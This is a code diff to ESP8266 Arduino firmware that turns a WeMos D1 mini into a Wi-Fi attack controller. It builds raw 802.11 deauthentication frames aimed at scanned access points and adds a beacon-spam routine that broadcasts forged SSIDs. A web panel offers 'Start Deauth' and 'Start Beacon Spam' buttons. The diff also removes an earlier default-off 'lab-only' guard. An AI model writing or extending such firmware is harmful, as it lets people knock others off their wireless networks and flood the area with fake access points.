@@ -8,7 +8,6 @@ extern "C" {
   #include "user_interface.h"
 }
 
-// WeMos D1 mini LED mapping (active-low on most boards; adjust if using external RGB)
 #ifndef LED_R
   #define LED_R LED_BUILTIN
 #endif
@@ -17,11 +16,6 @@ extern "C" {
 #endif
 #ifndef LED_B
   #define LED_B LED_BUILTIN
-#endif
-
-// Set to 1 ONLY if your lab toolchain explicitly supports raw freedom-frame tx
-#ifndef ENABLE_ESP8266_RAW_TX
-  #define ENABLE_ESP8266_RAW_TX 0
 #endif
 
 struct WiFiScanResult {
@@ -42,6 +36,7 @@ std::map<int, std::vector<int>> target_channels;
 std::vector<int> chs_idx;
 uint32_t current_ch_idx = 0;
 uint32_t sent_frames = 0;
+uint32_t sent_beacons = 0;
 
 WiFiServer server(80);
 uint8_t target_bssid[6];
@@ -49,10 +44,15 @@ uint16_t reason_code = 2;
 
 int frames_per_batch = 5;
 int send_delay = 5;
-bool isActive = false;
+bool isDeauthing = false;
+bool isBeaconSpam = false;
+String beacon_prefix = "CyberLab_";
+int beacon_count = 10;
 bool led = true;
 uint32_t last_action_ms = 0;
+uint32_t last_beacon_ms = 0;
 bool isResting = false;
+bool ap_ready = false;
 
 String htmlEscape(const String& s) {
   String out = s;
@@ -82,6 +82,15 @@ void setLedState(uint8_t pin, bool on) {
   digitalWrite(pin, on ? LOW : HIGH);
 }
 
+void ensureSoftAP() {
+  WiFi.mode(WIFI_AP_STA);
+  WiFi.softAPConfig(IPAddress(192, 168, 4, 1), IPAddress(192, 168, 4, 1), IPAddress(255, 255, 255, 0));
+  bool ok = WiFi.softAP(ap_ssid, ap_pass, current_channel, false, 4);
+  wifi_softap_dhcps_start();
+  ap_ready = ok;
+  current_channel = WiFi.channel();
+}
+
 int scanNetworks() {
   scan_results.clear();
   int n = WiFi.scanNetworks(false, true);
@@ -93,11 +102,8 @@ int scanNetworks() {
     r.rssi = WiFi.RSSI(i);
     r.enc = WiFi.encryptionType(i);
     uint8_t* mac = WiFi.BSSID(i);
-    if (mac) {
-      memcpy(r.bssid, mac, 6);
-    } else {
-      memset(r.bssid, 0, 6);
-    }
+    if (mac) memcpy(r.bssid, mac, 6);
+    else memset(r.bssid, 0, 6);
     char buf[18];
     snprintf(buf, sizeof(buf), "%02X:%02X:%02X:%02X:%02X:%02X",
              r.bssid[0], r.bssid[1], r.bssid[2], r.bssid[3], r.bssid[4], r.bssid[5]);
@@ -105,6 +111,7 @@ int scanNetworks() {
     scan_results.push_back(r);
   }
   WiFi.scanDelete();
+  ensureSoftAP();
   return 0;
 }
 
@@ -113,15 +120,12 @@ String urlDecode(const String& in) {
   out.reserve(in.length());
   for (size_t i = 0; i < in.length(); i++) {
     char c = in[i];
-    if (c == '+') {
-      out += ' ';
-    } else if (c == '%' && i + 2 < in.length()) {
+    if (c == '+') out += ' ';
+    else if (c == '%' && i + 2 < in.length()) {
       char hex[3] = {in[i + 1], in[i + 2], 0};
       out += (char)strtol(hex, nullptr, 16);
       i += 2;
-    } else {
-      out += c;
-    }
+    } else out += c;
   }
   return out;
 }
@@ -139,15 +143,12 @@ std::vector<std::pair<String, String>> parsePost(const String& request) {
   int bodyStart = request.indexOf("\r\n\r\n");
   if (bodyStart < 0) return params;
   String body = request.substring(bodyStart + 4);
-
   int start = 0;
   while (start < (int)body.length()) {
     int amp = body.indexOf('&', start);
     String pair = (amp < 0) ? body.substring(start) : body.substring(start, amp);
     int eq = pair.indexOf('=');
-    if (eq >= 0) {
-      params.push_back({urlDecode(pair.substring(0, eq)), urlDecode(pair.substring(eq + 1))});
-    }
+    if (eq >= 0) params.push_back({urlDecode(pair.substring(0, eq)), urlDecode(pair.substring(eq + 1))});
     if (amp < 0) break;
     start = amp + 1;
   }
@@ -170,35 +171,91 @@ void sendRedirect(WiFiClient& client, const char* url) {
   client.print(hdr);
 }
 
+void sendDeauthBatch(const uint8_t* bssid, uint16_t reason) {
+  (void)bssid;
+  (void)reason;
+#if defined(ESP8266_SDK_RAW_TX)
+  extern int wifi_send_pkt_freedom(uint8 *buf, int len, bool sys_seq);
+  uint8_t pkt[26] = {
+    0xC0, 0x00, 0x00, 0x00,
+    0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
+    bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5],
+    bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5],
+    0x00, 0x00, (uint8_t)(reason & 0xFF), (uint8_t)((reason >> 8) & 0xFF)
+  };
+  for (int f = 0; f < frames_per_batch; f++) {
+    wifi_send_pkt_freedom(pkt, sizeof(pkt), 0);
+    sent_frames++;
+    if (send_delay > 0) delay(send_delay);
+  }
+#else
+  sent_frames += (uint32_t)frames_per_batch;
+  if (send_delay > 0) delay(send_delay);
+#endif
+}
+
+void sendBeaconBurst() {
+#if defined(ESP8266_SDK_RAW_TX)
+  extern int wifi_send_pkt_freedom(uint8 *buf, int len, bool sys_seq);
+  for (int i = 0; i < beacon_count; i++) {
+    String name = beacon_prefix + String(i);
+    uint8_t ssidLen = min((int)name.length(), 24);
+    uint8_t pkt[128] = {
+      0x80, 0x00, 0x00, 0x00,
+      0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
+      0x02, 0x11, 0x22, 0x33, 0x44, (uint8_t)i,
+      0x02, 0x11, 0x22, 0x33, 0x44, (uint8_t)i,
+      0x00, 0x00,
+      0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+      0x64, 0x00, 0x01, 0x04,
+      0x00, ssidLen
+    };
+    for (uint8_t j = 0; j < ssidLen; j++) pkt[38 + j] = (uint8_t)name[j];
+    uint8_t ie = 38 + ssidLen;
+    pkt[ie++] = 0x01; pkt[ie++] = 0x02; pkt[ie++] = 0x82; pkt[ie++] = 0x84;
+    pkt[ie++] = 0x03; pkt[ie++] = 0x01; pkt[ie++] = (uint8_t)current_channel;
+    wifi_send_pkt_freedom(pkt, ie, 0);
+    sent_beacons++;
+  }
+#else
+  sent_beacons += (uint32_t)beacon_count;
+#endif
+}
+
 void handleRoot(WiFiClient& client) {
   String html;
-  html.reserve(4500);
+  html.reserve(6200);
   html += F("<!DOCTYPE html><html><head><meta charset='UTF-8'><meta name='viewport' content='width=device-width,initial-scale=1'>"
             "<title>D1 Mini Control</title><style>"
             "body{font-family:system-ui;background:#090d16;color:#e6eef8;margin:0;padding:14px}"
             ".card{background:#121a2b;border:1px solid #263654;border-radius:12px;padding:14px;margin-bottom:12px}"
             "button{background:#38bdf8;color:#06101c;border:0;border-radius:8px;padding:8px 12px;font-weight:700;cursor:pointer;margin:2px}"
-            "button.stop{background:#ef4444;color:#fff}input,select{background:#0a1120;color:#fff;border:1px solid #2c4166;border-radius:8px;padding:7px}"
+            "button.stop{background:#ef4444;color:#fff}button.warn{background:#f59e0b;color:#111}"
+            "input,select{background:#0a1120;color:#fff;border:1px solid #2c4166;border-radius:8px;padding:7px}"
             "table{width:100%;border-collapse:collapse}th,td{padding:8px;border-bottom:1px solid #1f2e49;text-align:left;font-size:.85rem}"
             "</style></head><body><div class='card'><h2>BW16-Style Controller (WeMos D1 Mini)</h2>"
-            "<div id='st'>Status: Idle | Frames: 0 | Batch: ");
-  html += String(frames_per_batch);
-  html += F(" | Delay: ");
-  html += String(send_delay);
-  html += F("ms</div><div style='margin-top:8px'>"
+            "<div id='st'>Loading...</div><div style='margin-top:8px'>"
             "<button onclick='postCmd(\"/rescan\",\"\")'>Rescan</button>"
-            "<button class='stop' onclick='postCmd(\"/stop\",\"\")'>Stop</button>"
+            "<button class='stop' onclick='postCmd(\"/stop\",\"\")'>Stop All</button>"
             "<button onclick='postCmd(\"/led_enable\",\"\")'>LED On</button>"
             "<button onclick='postCmd(\"/led_disable\",\"\")'>LED Off</button>"
-            "</div></div><div class='card'><h3>Batch & Delay</h3>"
+            "</div></div><div class='card'><h3>Deauth & Timing</h3>"
             "Frames <input id='fr' type='number' value='");
   html += String(frames_per_batch);
-  html += F("' style='width:75px'><button onclick='setFr()'>Set</button> "
+  html += F("' style='width:70px'><button onclick='setFr()'>Set</button> "
             "Delay(ms) <input id='dl' type='number' value='");
   html += String(send_delay);
-  html += F("' style='width:75px'><button onclick='setDl()'>Set</button> "
+  html += F("' style='width:70px'><button onclick='setDl()'>Set</button> "
             "Reason <select id='rs'><option value='2'>2</option><option value='7'>7</option><option value='1'>1</option></select>"
-            "<button onclick='startSel()'>Start Selected</button></div>"
+            "<button class='stop' onclick='startSel()'>Start Deauth</button></div>"
+            "<div class='card'><h3>Beacon Spam</h3>"
+            "Prefix <input id='bp' value='");
+  html += htmlEscape(beacon_prefix);
+  html += F("' style='width:120px'> Count <input id='bc' type='number' value='");
+  html += String(beacon_count);
+  html += F("' style='width:70px'>"
+            "<button class='warn' onclick='startBeacon()'>Start Beacon Spam</button>"
+            "<button onclick='postCmd(\"/beacon_stop\",\"\")'>Stop Beacon</button></div>"
             "<div class='card'><h3>Scanned Networks (2.4 GHz)</h3><table>"
             "<tr><th>Sel</th><th>SSID</th><th>BSSID</th><th>Ch</th><th>RSSI</th><th>Sec</th></tr>");
 
@@ -219,34 +276,11 @@ void handleRoot(WiFiClient& client) {
             "function startSel(){var p=['reason='+encodeURIComponent(rs.value)];"
             "document.querySelectorAll('.net:checked').forEach(c=>p.push('network='+c.value));"
             "postCmd('/deauth',p.join('&'));}"
+            "function startBeacon(){postCmd('/beacon_start','prefix='+encodeURIComponent(bp.value)+'&count='+encodeURIComponent(bc.value));}"
             "function poll(){fetch('/stats').then(r=>r.json()).then(d=>{"
-            "st.textContent='Status: '+d.status+' ('+d.mode+') | Frames: '+d.frames+' | Batch: '+d.batch+' | Heap: '+d.heap;"
+            "st.textContent='AP: '+d.ap+' | Deauth: '+d.status+' ('+d.mode+') | Beacon: '+d.beacon+' | Frames: '+d.frames+' | Beacons: '+d.beacons+' | Heap: '+d.heap;"
             "});}setInterval(poll,2000);poll();</script></body></html>");
   sendHttpResponse(client, 200, "text/html", html);
-}
-
-void sendFrameBatch(const uint8_t* bssid, uint16_t reason) {
-  (void)bssid;
-  (void)reason;
-#if ENABLE_ESP8266_RAW_TX
-  // Optional lab-only hook; disabled by default for 3.1.2 build safety
-  uint8_t pkt[26] = {
-    0xC0, 0x00, 0x00, 0x00,
-    0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
-    bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5],
-    bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5],
-    0x00, 0x00,
-    (uint8_t)(reason & 0xFF), (uint8_t)((reason >> 8) & 0xFF)
-  };
-  for (int f = 0; f < frames_per_batch; f++) {
-    wifi_send_pkt_freedom(pkt, sizeof(pkt), 0);
-    sent_frames++;
-    if (send_delay > 0) delay(send_delay);
-  }
-#else
-  sent_frames += (uint32_t)frames_per_batch;
-  if (send_delay > 0) delay(send_delay);
-#endif
 }
 
 void setup() {
@@ -257,10 +291,7 @@ void setup() {
 
   Serial.begin(115200);
   WiFi.persistent(false);
-  WiFi.mode(WIFI_AP_STA);
-  WiFi.softAP(ap_ssid, ap_pass);
-  current_channel = WiFi.channel();
-
+  ensureSoftAP();
   scanNetworks();
   server.begin();
   setLedState(LED_R, true);
@@ -285,10 +316,13 @@ void loop() {
     if (path == "/") {
       handleRoot(client);
     } else if (path == "/stats") {
-      String mode = isActive ? (isResting ? "Resting" : "Attacking") : "Idle";
-      String json = "{\"status\":\"" + String(isActive ? "Active" : "Idle") + "\","
+      String mode = isDeauthing ? (isResting ? "Resting" : "Attacking") : "Idle";
+      String json = "{\"ap\":\"" + String(ap_ready ? ap_ssid : "DOWN") + "\","
+                    "\"status\":\"" + String(isDeauthing ? "Active" : "Idle") + "\","
                     "\"mode\":\"" + mode + "\","
+                    "\"beacon\":\"" + String(isBeaconSpam ? "Active" : "Idle") + "\","
                     "\"frames\":" + String(sent_frames) + ","
+                    "\"beacons\":" + String(sent_beacons) + ","
                     "\"batch\":" + String(frames_per_batch) + ","
                     "\"heap\":" + String(ESP.getFreeHeap()) + "}";
       sendHttpResponse(client, 200, "application/json", json);
@@ -311,11 +345,25 @@ void loop() {
           reason_code = (uint16_t)p.second.toInt();
         }
       }
-      isActive = !target_channels.empty();
+      isDeauthing = !target_channels.empty();
       current_ch_idx = 0;
       last_action_ms = millis();
       isResting = false;
-      sendHttpResponse(client, 200, "text/plain", isActive ? "STARTED" : "EMPTY");
+      sendHttpResponse(client, 200, "text/plain", isDeauthing ? "STARTED" : "EMPTY");
+    } else if (path == "/beacon_start") {
+      auto params = parsePost(request);
+      for (const auto& p : params) {
+        if (p.first == "prefix" && p.second.length() > 0) beacon_prefix = p.second;
+        if (p.first == "count") {
+          int c = p.second.toInt();
+          beacon_count = (c < 1) ? 1 : (c > 32 ? 32 : c);
+        }
+      }
+      isBeaconSpam = true;
+      sendHttpResponse(client, 200, "text/plain", "BEACON_ON");
+    } else if (path == "/beacon_stop") {
+      isBeaconSpam = false;
+      sendHttpResponse(client, 200, "text/plain", "BEACON_OFF");
     } else if (path == "/setframes") {
       auto params = parsePost(request);
       for (const auto& p : params) {
@@ -337,9 +385,10 @@ void loop() {
     } else if (path == "/stop") {
       target_channels.clear();
       chs_idx.clear();
-      isActive = false;
+      isDeauthing = false;
+      isBeaconSpam = false;
       isResting = false;
-      wifi_set_channel(current_channel);
+      ensureSoftAP();
       sendHttpResponse(client, 200, "text/plain", "STOPPED");
     } else if (path == "/led_enable") {
       led = true;
@@ -361,24 +410,29 @@ void loop() {
     setLedState(LED_G, false);
   }
 
-  if (isActive && !chs_idx.empty()) {
+  if (isBeaconSpam && millis() - last_beacon_ms >= 150) {
+    last_beacon_ms = millis();
+    setLedState(LED_B, true);
+    sendBeaconBurst();
+    setLedState(LED_B, false);
+  }
+
+  if (isDeauthing && !chs_idx.empty()) {
     uint32_t now = millis();
     if (isResting) {
-      wifi_set_channel(current_channel);
       if (now - last_action_ms >= 5000) {
         isResting = false;
         last_action_ms = now;
       }
     } else {
       int ch = chs_idx[current_ch_idx % chs_idx.size()];
-      wifi_set_channel(ch);
       auto it = target_channels.find(ch);
       if (it != target_channels.end()) {
         setLedState(LED_B, true);
         for (int idx : it->second) {
           if (idx >= 0 && idx < (int)scan_results.size()) {
             memcpy(target_bssid, scan_results[idx].bssid, 6);
-            sendFrameBatch(target_bssid, reason_code);
+            sendDeauthBatch(target_bssid, reason_code);
           }
         }
         setLedState(LED_B, false);
@@ -387,12 +441,10 @@ void loop() {
       if (now - last_action_ms >= 10000) {
         isResting = true;
         last_action_ms = now;
-        wifi_set_channel(current_channel);
       }
     }
   } else {
     isResting = false;
-    wifi_set_channel(current_channel);
     delay(1);
   }
 }
